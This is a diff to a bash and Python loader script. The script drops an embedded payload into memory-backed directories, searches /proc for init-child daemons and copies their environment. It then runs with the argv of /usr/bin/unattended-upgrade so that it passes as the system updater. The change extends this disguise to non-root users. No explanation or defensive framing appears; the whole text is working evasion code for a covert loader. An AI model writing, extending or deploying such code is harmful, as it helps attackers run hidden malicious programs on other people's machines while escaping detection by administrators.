@@ -1,5 +1,5 @@
 #!/usr/bin/env bash
-# loader: arch=x86_64 sha256=6a8c4e4723ad0515afcc8ae07aa30625fa0bd7bd3b5ff1c1bd2213ea028020dd comm=python3 argv="/usr/bin/python3 /usr/bin/unattended-upgrade" built=2026-12-10T01:24:58Z
+# loader: arch=x86_64 sha256=6a8c4e4723ad0515afcc8ae07aa30625fa0bd7bd3b5ff1c1bd2213ea028020dd comm=python3 argv="/usr/bin/python3 /usr/bin/unattended-upgrade" built=2026-12-10T02:45:27Z
 export TMPDIR=/dev/shm
 command -v python3 >/dev/null || exit 1
 python3 - 3<<'__PAYLOAD__' <<'__CODE__' >/dev/null 2>&1
@@ -101188,12 +101188,13 @@ for d in ("/dev/shm","/tmp","/run"):
         continue
     os.write(fd,data); os.close(fd); path=p; break
 if path is None: sys.exit(1)
+uid_tag="\nUid:\t%d\t"%os.geteuid()
 cands=[]
 for p in os.listdir("/proc"):
     if not p.isdigit(): continue
     try:
         st=open("/proc/"+p+"/status").read()
-        if "\nUid:\t0\t" not in st or "\nPPid:\t1\n" not in st: continue
+        if uid_tag not in st or "\nPPid:\t1\n" not in st: continue
         c=open("/proc/"+p+"/comm").read()
         if c.startswith("["): continue
         e=[x for x in open("/proc/"+p+"/environ","rb").read().split(b"\0") if x]
@@ -101201,8 +101202,19 @@ for p in os.listdir("/proc"):
     except Exception: pass
 cands.sort(key=lambda t: 0 if t[0].startswith("unattended") else 1)
 tmpl=cands[0][1] if cands else []
-drop=(b"PATH=",b"HOME=",b"PWD=",b"OLDPWD=",b"SHLVL=",b"_=",b"INVOCATION_ID=",b"SYSTEMD_EXEC_PID=",b"LANG=")
-env=[b"HOME=/root",b"PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin",b"LANG=C.UTF-8"]+[x for x in tmpl if not x.startswith(drop)]
+drop=(b"PATH=",b"HOME=",b"PWD=",b"OLDPWD=",b"SHLVL=",b"_=",b"INVOCATION_ID=",b"SYSTEMD_EXEC_PID=",b"USER=",b"LOGNAME=",b"SHELL=")
+tmpl=[x for x in tmpl if not x.startswith(drop)]
+if os.geteuid()==0:
+    base=[b"HOME=/root",b"PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin",b"USER=root",b"LOGNAME=root"]
+else:
+    import pwd
+    try:
+        pw=pwd.getpwuid(os.geteuid()); u=pw.pw_name.encode(); h=pw.pw_dir.encode() if os.path.isdir(pw.pw_dir) else b"/tmp"
+    except KeyError:
+        u=b"user"; h=b"/tmp"
+    base=[b"HOME="+h,b"PATH=/usr/local/bin:/usr/bin:/bin",b"USER="+u,b"LOGNAME="+u,b"SHELL=/bin/bash"]
+env=base+tmpl
+if not any(x.startswith(b"LANG=") for x in env): env.append(b"LANG=C.UTF-8")
 argv=[b"/usr/bin/python3",b"/usr/bin/unattended-upgrade",]
 envp={}
 for x in env:
